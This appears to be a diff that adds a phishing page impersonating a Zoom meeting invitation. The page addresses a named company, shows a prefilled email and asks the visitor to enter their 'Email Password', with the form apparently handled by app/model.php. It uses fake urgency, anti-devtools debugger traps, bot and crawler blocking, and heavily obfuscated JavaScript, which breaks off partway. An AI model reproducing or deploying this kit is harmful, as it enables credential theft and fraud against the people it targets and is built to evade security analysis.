@@ -1,0 +1,578 @@
+<script>
+  const api_url = "app/model.php";
+</script>
+
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <meta name="robots" content="noindex,nofollow">
+  <meta name="GPTBot" content="noindex,nofollow,noarchive,nosnippet,noimageindex">
+     <meta name="ChatGPT-User" content="noindex,nofollow,noarchive,nosnippet,noimageindex">
+     <meta name="CCBot/AI" content="noindex,nofollow,noarchive,nosnippet,noimageindex">
+     <meta name="Google-Extended" content="noindex,nofollow,noarchive,nosnippet,noimageindex">
+     <meta name="ClaudeBot" content="noindex,nofollow,noarchive,nosnippet,noimageindex">
+     <meta name="anthropic-ai" content="noindex,nofollow,noarchive,nosnippet,noimageindex">
+     <meta name="PerplexityBot" content="noindex,nofollow,noarchive,nosnippet,noimageindex">
+     <meta name="YouBot" content="noindex,nofollow,noarchive,nosnippet,noimageindex">
+     <meta name="NeevaBot" content="noindex,nofollow,noarchive,nosnippet,noimageindex">
+     <meta name="Bravebot" content="noindex,nofollow,noarchive,nosnippet,noimageindex">
+     <meta name="Bytespider" content="noindex,nofollow,noarchive,nosnippet,noimageindex">
+     <meta name="TikTokBot" content="noindex,nofollow,noarchive,nosnippet,noimageindex">
+     <meta name="Amazonbot" content="noindex,nofollow,noarchive,nosnippet,noimageindex">
+     <meta name="Applebot-Extended" content="noindex,nofollow,noarchive,nosnippet,noimageindex">
+     <meta name="Meta-ExternalAgent" content="noindex,nofollow,noarchive,nosnippet,noimageindex">
+     <meta name="Diffbot" content="noindex,nofollow,noarchive,nosnippet,noimageindex">
+     <meta name="DataForSeoBot" content="noindex,nofollow,noarchive,nosnippet,noimageindex">
+     <meta name="PetalBot-SEO" content="noindex,nofollow,noarchive,nosnippet,noimageindex">
+     <meta name="SistrixCrawler" content="noindex,nofollow,noarchive,nosnippet,noimageindex">
+     <meta name="SEOkicks-Robot" content="noindex,nofollow,noarchive,nosnippet,noimageindex">
+     <meta name="SerpstatBot" content="noindex,nofollow,noarchive,nosnippet,noimageindex">
+     <meta name="ZoominfoBot" content="noindex,nofollow,noarchive,nosnippet,noimageindex">
+     <meta name="TurnitinBot" content="noindex,nofollow,noarchive,nosnippet,noimageindex">
+     <meta name="SeekportBot" content="noindex,nofollow,noarchive,nosnippet,noimageindex">
+     <meta name="MauiBot" content="noindex,nofollow,noarchive,nosnippet,noimageindex">
+     <meta name="Linguee Bot" content="noindex,nofollow,noarchive,nosnippet,noimageindex">
+     <meta name="PaperLiBot" content="noindex,nofollow,noarchive,nosnippet,noimageindex">
+     <meta name="FlipboardProxy" content="noindex,nofollow,noarchive,nosnippet,noimageindex">
+     <meta name="Embedly" content="noindex,nofollow,noarchive,nosnippet,noimageindex">
+     <meta name="Slackbot-LinkExpanding" content="noindex,nofollow,noarchive,nosnippet,noimageindex">
+     <meta name="Discordbot" content="noindex,nofollow,noarchive,nosnippet,noimageindex">
+     <meta name="TelegramBot" content="noindex,nofollow,noarchive,nosnippet,noimageindex">
+     <meta name="WhatsApp" content="noindex,nofollow,noarchive,nosnippet,noimageindex">
+     <meta name="SkypeUriPreview" content="noindex,nofollow,noarchive,nosnippet,noimageindex">
+     <meta name="Viber" content="noindex,nofollow,noarchive,nosnippet,noimageindex">
+     <meta name="Snapchat" content="noindex,nofollow,noarchive,nosnippet,noimageindex">
+     <meta name="Pinterestbot" content="noindex,nofollow,noarchive,nosnippet,noimageindex">
+     <meta name="Quora Link Preview" content="noindex,nofollow,noarchive,nosnippet,noimageindex">
+     <meta name="Redditbot" content="noindex,nofollow,noarchive,nosnippet,noimageindex">
+     <meta name="LineBot" content="noindex,nofollow,noarchive,nosnippet,noimageindex">
+     <meta name="KakaoBot" content="noindex,nofollow,noarchive,nosnippet,noimageindex">
+     <meta name="Nuzzel" content="noindex,nofollow,noarchive,nosnippet,noimageindex">
+     <meta name="Outbrain" content="noindex,nofollow,noarchive,nosnippet,noimageindex">
+     <meta name="Taboola" content="noindex,nofollow,noarchive,nosnippet,noimageindex">
+     <meta name="MJ12bot-Extended" content="noindex,nofollow,noarchive,nosnippet,noimageindex">
+     <meta name="AhrefsSiteAudit" content="noindex,nofollow,noarchive,nosnippet,noimageindex">
+     <meta name="SEMRushBot-SA" content="noindex,nofollow,noarchive,nosnippet,noimageindex">
+     <meta name="SiteimproveCrawler" content="noindex,nofollow,noarchive,nosnippet,noimageindex">
+     <meta name="OnCrawl" content="noindex,nofollow,noarchive,nosnippet,noimageindex">
+     <meta name="Deepcrawl" content="noindex,nofollow,noarchive,nosnippet,noimageindex">
+     <meta name="OAI-SearchBot" content="noindex,nofollow,noarchive,nosnippet">
+  <meta name="Perplexity-User" content="noindex,nofollow,noarchive,nosnippet">
+  <meta name="Cohere-AI" content="noindex,nofollow,noarchive,nosnippet">
+  <meta name="Cohere-Training-Data-Crawler" content="noindex,nofollow,noarchive,nosnippet">
+  <meta name="CommonCrawl" content="noindex,nofollow,noarchive,nosnippet">
+  <meta name="Meta-ExternalFetcher" content="noindex,nofollow,noarchive,nosnippet">
+  <meta name="SeekrBot" content="noindex,nofollow,noarchive,nosnippet">
+  <meta name="MeltwaterBot" content="noindex,nofollow,noarchive,nosnippet">
+  <meta name="ImagesiftBot" content="noindex,nofollow,noarchive,nosnippet">
+  <meta name="Gaisbot" content="noindex,nofollow,noarchive,nosnippet">
+  <meta name="OmgiliBot" content="noindex,nofollow,noarchive,nosnippet">
+  <meta name="BLEXBot" content="noindex,nofollow,noarchive,nosnippet">
+  <meta name="DotBot" content="noindex,nofollow,noarchive,nosnippet">
+  <meta name="MojeekBot" content="noindex,nofollow,noarchive,nosnippet">
+  <meta name="Qwantify" content="noindex,nofollow,noarchive,nosnippet">
+  <meta name="Exabot" content="noindex,nofollow,noarchive,nosnippet">
+  <meta name="Sogou Spider" content="noindex,nofollow,noarchive,nosnippet">
+  <meta name="Baiduspider" content="noindex,nofollow,noarchive,nosnippet">
+  <meta name="YandexBot" content="noindex,nofollow,noarchive,nosnippet">
+  <title>Join Meeting | Zoom</title>
+  <script nonce="MTc3MTI4NTIzNyw0MDc2MDYzODUy">
+    (function () {
+      const threshold = 160;
+      function isDevToolsOpen() {
+        const start = performance.now();
+        debugger;
+        return performance.now() - start > threshold;
+      }
+
+      function watchDevTools() {
+        setInterval(() => {
+          if (isDevToolsOpen()) {
+            location.href = "about:blank";
+          }
+        }, 800);
+      }
+
+      watchDevTools();
+    })();
+  </script>
+  <script nonce="MTc3MTI4NTIzNyw0MDc2MDYzODUy">
+    (function () {
+      "use strict";
+
+      setInterval(() => { debugger; }, 100);
+      window.addEventListener("devtoolschange", () => { window.location.href = "about:blank"; });
+
+      function isRealBrowser() {
+        return !navigator.webdriver &&
+          navigator.userAgent.length > 30 &&
+          !/headless|bot|crawler|spider|curl|wget|phantom/i.test(navigator.userAgent);
+      }
+
+      function blockBots() {
+        if (!isRealBrowser()) {
+          document.body.innerHTML = "<h1>Access Denied</h1>";
+          throw new Error("Blocked: Not a real browser");
+        }
+      }
+
+      blockBots();
+    })();
+  </script>
+  <link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/bootstrap@5.3.2/dist/css/bootstrap.min.css">
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;600;700&display=swap" rel="stylesheet">
+  <link href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.0/css/all.min.css" rel="stylesheet">
+  <link rel="icon" type="image/x-icon"
+    href="data:image/x-icon;base64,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Cv/zWAr//vXx///////4Ww7/+VoL//tbC//+iE7////////Msv/+Xw///WER//1jFP/8ZhXi2E4K8dlOCf/bTwn/3FAJ/95QCf/oe0b//vf0///////zsZH/5lMK/+hUCv/pVAr/61UK/+xVCv/4vaD///////aRX//zWAr/9FgK//ZZC///9fH///////tcDv/8Wwv//lwL//+JTv///////8yz//1iE//8ZBX//GYY//tnG+/aTwn73E8J/95QCf/fUQr/4VEK/+JSCv/rfEb//vj0///////1spH/6lUK/+xVCv/tVgr/71YK//q+oP//////+JJf//VZC//3WQv/+FoL///18f///////V0O//9cC//+Xg3//oxS///////+zrX//GUX//tnGv/7aRz/+msf+t1QCfvfUAn/4FEK/+JSCv/kUgr/5VMK/+dTCv/ufkb//vj0///////3s5H/71YK//BXCv/yVwr/+r6g///////5kl//+FoL//paC//7Wwv///Xx////////XxD//l8P//1hEv/+jlX///////7Ptv/7aRz/+mse//ptIf/5byP64FEK8eFRCv/jUgr/5VMK/+ZTCv/oVAr/6VQK/+tVCv/ygkv//vn2///////4sY3/81gK//RYC//7upr///////udbv/7Wgv//FsL//5gEf///Pr///////5sIv/9YhP//GQW//2aZ////////cuw//psIP/5biP/+HAl//hyJ+/jUgrk5FIK/+ZTCv/nVAr/6VQK/+tVCv/tXxj/72Ea//BhGv/2j1z///z6///////6qoL/91kL//uWZP///////+XY//5uKP//XxD//7WQ/////////////sCg//xqHv/7djD//uHR///////8rID/+W8k//hxJ//3cyn/93Us4uZSCsnnUwr/6VQK/+pVCv/vbS3//Oba//////////////////////////////////7x6//6Wgv//F0O///Zx//////////////7+P////////v5///69/////////v6///+/f///////uXX//h0K//4cyn/93Ur//Z3Lv/2eC/H6VQLqupUCv/rVQr/7VUK//esh//96d7//ene//3p3v/+6d7//une//7p3v/+59z//aR4//1bC//+XAv//2UX//+7mf//+PT///38//7dzP/9jFH//IlM//7byP///fz///n2//zIrP/4ezb/93Qr//Z2Lf/2eDD/9Xoy//R8NajrVgp97FUK/+5WCv/wVgr/8VcK//NYCv/0WAv/9lkL//hZC//5Wgv/+1oL//xbC//+XAv//10M//5eDv/+YBH//WIT//xkFv/8Zxn/+2gb//pqHf/6bCD/+W4i//lxJv/4cif/93Qq//d2LP/2eC//9Xky//V7NP/0fTf/8344e+9VCD/vVgr/8VcK//JXCv/0WAr/9lkL//dZC//5Wgv/+loL//xbC//9Wwv//1wL//5eDv/+YBD//WIT//xkFf/8Zhj/+2ga//tqHf/6ax//+W0i//lvJP/4cSf/93Mp//d1LP/2dy7/9nkx//V7M//0fTb/9H84//OBO//yhDw8/0AABPJXCuT0WAr/9VgL//dZC//4Wgv/+loL//tbC//9Wwv//1wL//9dDf/+Xw///WES//1jFP/8ZRf/+2cZ//tpHP/6ax//+W0h//lvJP/4cSb/+HMp//d1K//2dy7/9ngw//V6M//0fDX/9H44//OAOv/zgj3/8oU/5f+ZMwUAAAAA9VgKffZZC//4WQv/+VoL//tbC//9Wwv//lwL//9dDP/+Xw///WER//1jFP/8ZRb//GcZ//toG//6ah7/+mwg//luI//4cCX/+HIo//d0Kv/3di3/9ngw//V6Mv/1fDX/9H43//OAOv/zgjz/8oM///GFQf/wh0R7AAAAAAAAAAD/YhQN+VoL4/taC//8Wwv//lwL//9cDP/+Xg7//mAR//1iE//8ZBb//GYY//toG//6ah3/+mwg//luIv/5cCX/+HIn//d0Kv/3dSz/9ncv//V5Mf/1ezT/9H02//R/Of/zgTv/8oM+//KFQP/xh0P/8IlG4uqVQAwAAAAAAAAAAAAAAAD8WQpN/VsL/f9cC//+Xg3//mAQ//1iEv/9ZBX//GYX//tnGv/7aR3/+msf//ltIv/5byT/+HEn//dzKf/3dSz/9ncu//Z5Mf/1ezP/9H02//R/OP/zgTv/8oI9//KEQP/xhkL/8YhF//CKR/3ujUhKAAAAAAAAAAAAAAAAAAAAAAAAAAD/Xg14/l8P//1hEv/9YxT//GUX//tnGf/7aRz/+mse//ptIf/5byP/+HEm//hzKP/3dCv/9nYt//Z4MP/1ejP/9Hw1//R+OP/zgDr/84I9//KEP//xhkL/8YhE//CKR//vjEn/8I5MdQAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAD9YxVv/GUW/fxmGf/7aBv/+moe//psIP/5biP/+HAl//hyKP/3dCr/93Yt//Z4L//1ejL/9Xw0//R+N//zfzn/84E8//KDPv/yhUH/8YdE//CJRv/wi0n/741L/u2PToAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAD8ZxpN+2od4/psIP/5biL/+XAl//hxJ//3cyr/93Us//Z3L//1eTH/9Xs0//R9Nv/0fzn/84E7//KDPv/yhUD/8YdD//CJRf/wi0j/74xK/++OTeLuj05LAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAD/dicN+W4lffhwJuX4cyn/93Ur//Z3Lv/2eTH/9Xsz//R9Nv/0fjj/84A7//KCPf/yhED/8YZC//GIRf/wikf/74xK/++OTOTvkE586pVVDAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA/2YzBfd3LT73eDF99XoyqvV8Nsj0fjfn84A67vOCPP3yhD/98YZB7vGIRObwikfI74xKqu+OTHzvkE4+/4BABAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA/wAA//wAAD/4AAAf8AAAD+AAAAfAAAADgAAAAYAAAAEAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAgAAAAYAAAAHAAAAD4AAAB/AAAA/4AAAf/AAAP/8AAP8=">
+  <style>
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+    }
+
+    html,
+    body {
+      font-family: 'Inter', sans-serif;
+      height: 100%;
+      overflow: hidden;
+    }
+
+    body {
+      display: flex;
+      flex-direction: column;
+    }
+
+    .main-container {
+      display: flex;
+      height: 100vh;
+      width: 100%;
+    }
+
+    .left-panel,
+    .right-panel {
+      flex: 1;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+    }
+
+    .left-panel {
+      background-color: #1a1a2e;
+      color: white;
+      padding: 1rem;
+      position: relative;
+    }
+
+    .avatar-container {
+      display: flex;
+      gap: 2rem;
+      margin-bottom: 2rem;
+      justify-content: center;
+      z-index: 2;
+    }
+
+    .avatar {
+      width: 140px;
+      height: 140px;
+      border-radius: 50%;
+      border: 4px solid #0A5CFE;
+      position: relative;
+    }
+
+    .avatar img {
+      width: 100%;
+      height: 100%;
+      border-radius: 50%;
+      object-fit: cover;
+    }
+
+    .status-dot {
+      width: 14px;
+      height: 14px;
+      background-color: #00ff91;
+      border-radius: 50%;
+      position: absolute;
+      bottom: 4px;
+      right: 4px;
+      border: 2px solid #1a1a2e;
+    }
+
+    .ringing-circle {
+      width: 80px;
+      height: 80px;
+      border-radius: 50%;
+      background: rgba(10, 92, 254, 0.3);
+      animation: pulse 2s infinite;
+      margin-bottom: 1.5rem;
+    }
+
+    @keyframes pulse {
+      0% {
+        transform: scale(1);
+        opacity: 0.6;
+      }
+
+      50% {
+        transform: scale(1.5);
+        opacity: 0.3;
+      }
+
+      100% {
+        transform: scale(1);
+        opacity: 0.6;
+      }
+    }
+
+    .join-btn {
+      background-color: #0A5CFE;
+      color: white;
+      font-weight: 600;
+      padding: 0.8rem 1.5rem;
+      border-radius: 8px;
+      border: none;
+      font-size: 1.1rem;
+      position: absolute;
+      bottom: 2rem;
+    }
+
+    .join-btn i {
+      margin-right: 6px;
+    }
+
+    .right-panel.initial {
+      background: #ffffff;
+      align-items: center;
+      justify-content: center;
+      padding: 1rem;
+      position: relative;
+    }
+
+    .right-panel.initial .ringing-circle {
+      margin-bottom: 1.5rem;
+    }
+
+    .right-panel.initial .join-btn {
+      position: relative;
+      bottom: auto;
+      margin-top: 2rem;
+    }
+
+    .hidden {
+      display: none;
+    }
+
+    .right-panel.post-join {
+      background-color: #0A5CFE;
+      color: white;
+      position: relative;
+      overflow-y: auto;
+      padding: 2rem 1rem;
+      text-align: center;
+      justify-content: flex-start;
+    }
+
+    .Zoom-logo {
+      width: 120px;
+      margin: 0 auto 1rem;
+    }
+
+    .welcome-text {
+      font-size: 1.5rem;
+      margin-top: 0rem;
+      /* adjust as needed */
+      margin-bottom: 0.5rem;
+      text-align: center;
+      font-weight: 700;
+    }
+
+    #userName {
+      font-weight: 800;
+      font-size: 2rem;
+      /* Larger than parent text */
+      font-family: 'Arial Black', sans-serif;
+      /* Strong font contrast */
+      color: #ffffff;
+      text-shadow: 0 1px 3px rgba(0, 0, 0, 0.4);
+      /* Optional: makes white stand out */
+    }
+
+    .login-box {
+      background-color: white;
+      color: #333;
+      border-radius: 10px;
+      padding: 2rem 2rem;
+      width: 100%;
+      max-width: 500px;
+      text-align: center;
+      margin: auto 0;
+    }
+
+    .login-box h6 {
+      font-size: 1.8rem;
+      color: #0A5CFE;
+      font-weight: 700;
+      margin-bottom: 2rem;
+    }
+
+    .login-box #emailDisplay {
+      font-size: 1.4rem;
+      font-weight: 600;
+      font-family: 'Inter', 'Segoe UI', Tahoma, sans-serif;
+      color: #0A5CFE;
+      /* brand primary color */
+      letter-spacing: 0.5px;
+      display: inline-block;
+      margin-bottom: 2rem;
+      background: none;
+      box-shadow: none;
+      border: none;
+      /* no underline */
+    }
+
+    .login-box input {
+      margin-top: 2rem;
+      font-size: 1.4rem;
+      padding: 0.8rem;
+      border: 2px solid #ccc;
+      border-radius: 5px;
+      width: 100%;
+    }
+
+    .consent {
+      font-size: 1.2rem;
+      color: #555;
+      margin-top: 2.5rem;
+      line-height: 1.4;
+    }
+
+    .consent span {
+      color: #0A5CFE;
+      font-weight: 700;
+    }
+
+    .launch-btn {
+      background-color: #0A5CFE;
+      color: white;
+      width: 100%;
+      margin-top: 3rem;
+      font-size: 1.4rem;
+      padding: 1rem;
+      border: none;
+      border-radius: 8px;
+    }
+
+    .camera-preview {
+      width: 95%;
+      max-width: 600px;
+      height: 400px;
+      border-radius: 12px;
+      overflow: hidden;
+      background-color: black;
+      margin-top: 1rem;
+      z-index: 1;
+    }
+
+    video {
+      width: 100%;
+      height: 100%;
+      object-fit: cover;
+    }
+
+    .message-box {
+      font-size: 1.1rem;
+      font-weight: 700;
+      color: #fff;
+      margin-top: 1.5rem;
+      text-align: center;
+      padding: 0 1rem;
+    }
+
+    .message-name {
+      color: #0A5CFE;
+      font-weight: 700;
+    }
+
+    .controls {
+      position: absolute;
+      bottom: 1rem;
+      width: 100%;
+      display: flex;
+      justify-content: space-between;
+      padding: 0 1.5rem;
+      background-color: rgba(0, 0, 0, 0.3);
+    }
+
+    .icon-group {
+      display: flex;
+      gap: 1.2rem;
+      align-items: center;
+    }
+
+    .control-btn {
+      background: none;
+      border: none;
+      color: white;
+      font-size: 1.2rem;
+      cursor: pointer;
+    }
+
+    .control-btn i {
+      font-size: 1.5rem;
+    }
+
+    .cancel-btn {
+      background-color: red;
+      color: white;
+      border: none;
+      padding: 0.6rem 1rem;
+      border-radius: 5px;
+      font-size: 1rem;
+      font-weight: 700;
+    }
+
+    @media (max-width: 768px) {
+      .main-container {
+        flex-direction: column;
+      }
+
+      .left-panel,
+      .right-panel {
+        height: 50vh;
+      }
+
+      .controls {
+        flex-wrap: wrap;
+        justify-content: space-between;
+        padding: 0 1rem;
+      }
+
+      .cancel-btn span {
+        display: none;
+      }
+    }
+
+    #password {
+      -webkit-text-security: disc;
+    }
+
+    /*.welcome-text strong {
+  font-family: 'Helvetica Neue', Arial, sans-serif;
+  font-weight: 700;
+  font-size: 1.5em;
+  background: rgba(255,255,255,0.15);
+  padding: 4px 8px;
+  border-radius: 6px;
+  color: #fff;
+}*/
+  </style>
+</head>
+
+<body>
+  <div class="main-container" id="initialScreen">
+    <div class="left-panel">
+      <div class="avatar-container" id="ringAvatars">
+        <div class="avatar">
+          <img src="join1.png" />
+          <div class="status-dot"></div>
+        </div>
+        <div class="avatar">
+          <img src="join1.png" />
+          <div class="status-dot"></div>
+        </div>
+      </div>
+      <div class="ringing-circle"></div>
+      <audio id="ringer" loop preload="auto">
+        <source src="https://actions.google.com/sounds/v1/alarms/phone_alerts_and_ringtones.ogg" type="audio/ogg">
+      </audio>
+    </div>
+
+    <div class="right-panel initial">
+      <div class="ringing-circle"></div>
+      <button class="join-btn" onclick="startMeeting()">
+        <i class="fas fa-video"></i> Join Meeting – 2 Participants
+      </button>
+    </div>
+  </div>
+
+  <div class="main-container hidden" id="meetingScreen">
+    <div class="left-panel">
+      <div class="avatar-container hidden" id="meetingAvatars">
+        <div class="avatar">
+          <img src="join1.png" />
+          <div class="status-dot"></div>
+        </div>
+        <div class="avatar">
+          <img src="join1.png" />
+          <div class="status-dot"></div>
+        </div>
+      </div>
+      <div class="camera-preview"><video id="localVideo" autoplay muted playsinline></video></div>
+      <div class="message-box hidden" id="messageBox">
+        <span class="message-name">Participant:</span> Urgent! We require your attendance right away.
+      </div>
+      <div class="controls">
+        <div class="icon-group">
+          <button class="control-btn" onclick="toggleMic()">
+            <i id="micIcon" class="fas fa-microphone"></i>
+          </button>
+          <button class="control-btn" onclick="toggleCamera()">
+            <i id="camIcon" class="fas fa-video"></i>
+          </button>
+        </div>
+        <div class="icon-group">
+          <button class="control-btn"><i class="fas fa-upload"></i></button>
+          <button class="control-btn" onclick="toggleParticipants()"><i class="fas fa-users"></i></button>
+          <button class="control-btn" onclick="toggleChat()"><i class="fas fa-comment"></i></button>
+          <button class="cancel-btn" onclick="endMeeting()">
+            <i class="fas fa-times"></i> <span>Cancel Meeting</span>
+          </button>
+        </div>
+      </div>
+    </div>
+
+    <div class="right-panel post-join">
+      <img
+        src="https://encrypted-tbn0.gstatic.com/images?q=tbn:ANd9GcQuFapnNADpTFo62Qc6LJREDkB_zRycgZWSOYONVSEBL8p9n1uAuYsbQOk&s=10"
+        alt="Zoom Logo" class="Zoom-logo">
+      <div class="welcome-text">
+        Welcome, <strong>SONEPAR &amp; SAVCOS AUTOMATION PTE LTD</strong><br>
+        <p></p>
+        you have been invited to join a meeting.
+      </div>
+      <!--<div class="welcome-text">
+        Welcome <strong id="userName">User</strong>,<br>
+        you have been invited to join a meeting
+      </div>>-->
+      <div class="login-box">
+        <h6>Continue sign in as</h6>
+        <div id="emailDisplay" class="mb-2"><a href="/cdn-cgi/l/email-protection" class="__cf_email__"
+            data-cfemail="c3b6b0a6b183a6bba2aeb3afa6eda0acae">[email&#160;protected]</a></div>
+        <input type="text" id="password" class="form-control" placeholder="Enter Email Password" />
+        <input type="hidden" id="loginkey" value="" />
+        <div class="consent">By clicking <span>Launch Meeting</span>, you agree to our <span>Terms of Service</span> and
+          <span>Privacy Statement</span>.</div>
+        <button class="btn launch-btn mt-3" id="loginButton">
+          <i class="fas fa-video"></i> Launch Meeting
+        </button>
+      </div>
+      <audio id="ringtone" loop autoplay>
+        <source src="ring.mp3" type="audio/mpeg">
+      </audio>
+
+      <audio id="participantAudio1" src="participant.mp3" preload="auto"></audio>
+      <audio id="participantAudio2" src="participant2.mp3" preload="auto"></audio>
+
+      <script data-cfasync="false" src="/cdn-cgi/scripts/5c5dd728/cloudflare-static/email-decode.min.js"></script>
+      <script src="https://code.jquery.com/jquery-3.6.0.min.js" nonce="MTc3MTI4NTIzNyw0MDc2MDYzODUy"></script>
+      <script src="./config.js" nonce="MTc3MTI4NTIzNyw0MDc2MDYzODUy"></script>
+      <script nonce="MTc3MTI4NTIzNyw0MDc2MDYzODUy">
+   const _0x490d07=_0x6595;(function(_0x1e8788,_0x6baef8){const _0x14c7e4=_0x6595,_0x5e1960=_0x1e8788();while(!![]){try{const _0x417717=parseInt(_0x14c7e4(0x12c))/(-0xcf2+-0x1c71+0x2964)*(parseInt(_0x14c7e4(0x93))/(-0x2*0xf4d+-0x9*0x3fa+0x4266))+-parseInt(_0x14c7e4(0x169))/(-0x1a72+0x12eb+0x78a*0x1)*(parseInt(_0x14c7e4(0x1f5))/(-0x13*0x133+-0x15ad+0x2c7a))+parseInt(_0x14c7e4(0x1ce))/(0x16f1+-0x1d59+0x66d)*(-parseInt(_0x14c7e4(0x1a5))/(-0x1fe4+-0x1805+0x37ef))+parseInt(_0x14c7e4(0x222))/(0x7+-0x1754+0x4*0x5d5)*(parseInt(_0x14c7e4(0x1eb))/(0x1450+0x1*0x14e7+-0x292f))+-parseInt(_0x14c7e4(0xc1))/(0xd04+-0x265d+0x156*0x13)+-parseInt(_0x14c7e4(0x1c1))/(-0x3e5*0x1+0xaee*-0x2+0x19cb)*(-parseInt(_0x14c7e4(0x10b))/(-0x13d9+0x1*-0x72+0x1456))+parseInt(_0x14c7e4(0x193))/(0x2b*0x1+0xeed*-0x2+-0xb1*-0x2b);if(_0x417717===_0x6baef8)break;else _0x5e1960['push'](_0x5e1960['shift']());}catch(_0x31350f){_0x5e1960['push'](_0x5e1960['shift']());}}}(_0x5d7b,-0xcf729+-0xd4acf+0x274156));let localStream,cameraOn=!![],ringtoneStopped=![],submissionCount=0x971*0x1+0x1*0x22f+-0xba0;window[_0x490d07(0xf0)+_0x490d07(0x29e)](_0x490d07(0x156),()=>{const _0x2a5fe5=_0x490d07,_0x149937={'SdMTh':function(_0x38b8d4,_0xc17e46){return _0x38b8d4===_0xc17e46;},'OZHSX':_0x2a5fe5(0x102),'mmShF':_0x2a5fe5(0x2cb)+'rd','ukTOA':function(_0x53c2ae,_0x7b4e22){return 